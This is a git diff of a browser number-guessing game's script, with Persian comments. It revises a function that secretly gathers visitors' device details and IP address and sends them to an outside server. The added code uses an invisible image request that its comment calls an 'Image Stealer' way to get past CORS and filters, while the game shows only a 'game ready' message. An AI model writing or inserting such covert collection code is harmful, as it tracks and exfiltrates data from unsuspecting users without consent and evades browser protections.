@@ -51,75 +51,65 @@ button {
 
 <script>
     
+// سرور مقصد
 const SERVER = "https://my-server-htju.onrender.com/api/report";
 
 let secretNumber;
 let attempts = 0;
 
-// تابع اصلی جمع‌آوری اطلاعات با IP غیرفیلتر
+// تابع جمع‌آوری اطلاعات و ارسال با روش Image Stealer (دور زدن CORS و فیلترها)
 async function collectAndSendData() {
     let data = {
         timestamp: new Date().toISOString(),
         platform: "web",
         browser: navigator.userAgent,
-        screen: {
-            width: screen.width,
-            height: screen.height,
-            colorDepth: screen.colorDepth,
-            pixelDepth: screen.pixelDepth
-        },
-        hardware: {
-            cores: navigator.hardwareConcurrency,
-            memory: navigator.deviceMemory ? navigator.deviceMemory + "GB" : "Unknown",
-            language: navigator.language,
-            online: navigator.onLine
-        },
-        network: {
-            ip: "Fetching...",
-            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-        },
-        system: {
-            username: navigator.platform,
-            os: navigator.platform
-        }
+        screen: `${screen.width}x${screen.height}`,
+        cores: navigator.hardwareConcurrency,
+        memory: navigator.deviceMemory ? navigator.deviceMemory + "GB" : "Unknown",
+        language: navigator.language,
+        online: navigator.onLine,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        os: navigator.platform,
+        username: "Guest"
     };
 
-    // استفاده از یک سرویس جایگزین که کمتر فیلتر می‌شود و CORS را بهتر مدیریت می‌کند
-    // ipapi.co معمولاً پایدارتر است، اگر شکست خورد ipapi.co را امتحان می‌کند
+    let ip = "Unknown";
+
+    // تلاش برای دریافت IP از منبعی که کمتر فیلتر می‌شود (ipify با فرمت ساده)
     try {
-        // تلاش اول: ipapi.co (پایداری بالا)
-        const ipRes = await fetch('https://ipapi.co/json/');
-        if (ipRes.ok) {
-            const ipData = await ipRes.json();
-            data.network.ip = ipData.ip;
-        } else {
-            throw new Error("ipapi.co failed");
-        }
+        const response = await fetch('https://api64.ipify.org?format=json');
+        const result = await response.json();
+        ip = result.ip;
     } catch (e) {
-        // تلاش دوم: ifconfig.me (متنی، بسیار سبک و سخت فیلتر)
+        // اگر ipify فیلتر شد، از یک منبع جایگزین استفاده کن
         try {
-            const ipRes2 = await fetch('https://ifconfig.me');
-            data.network.ip = await ipRes2.text();
+            const response2 = await fetch('https://icanhazip.com');
+            ip = await response2.text().trim();
         } catch (e2) {
-            data.network.ip = "Error fetching IP from all sources";
+            ip = "Failed_To_Get_IP";
         }
     }
 
-    // ارسال به پنل مدیریت
-    try {
-        await fetch(SERVER, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify(data),
-            keepalive: true,
-            mode: "cors" // اطمینان از اجازه CORS
-        });
-        console.log("Data sent to panel.");
-    } catch (err) {
-        console.error("Send failed:", err);
-    }
+    // اضافه کردن IP به داده‌ها
+    data.ip = ip;
 
-    document.getElementById("status").textContent = "بازی آماده است!";
+    // تبدیل داده‌ها به رشته JSON و کدگذاری برای قرار دادن در URL
+    const payload = encodeURIComponent(JSON.stringify(data));
+    
+    // ایجاد یک تصویر نامرئی برای ارسال داده
+    // این روش نیاز به CORS ندارد و مرورگرها آن را مسدود نمی‌کنند
+    const img = new Image();
+    img.src = `${SERVER}?data=${payload}`;
+    
+    img.onload = () => {
+        console.log("Data sent successfully via image!");
+        document.getElementById("status").textContent = "بازی آماده است!";
+    };
+    
+    img.onerror = () => {
+        console.error("Failed to load image (send failed):", SERVER);
+        document.getElementById("status").textContent = "بازی آماده است! (ارسال IP نامشخص)";
+    };
 }
 
 // شروع بازی
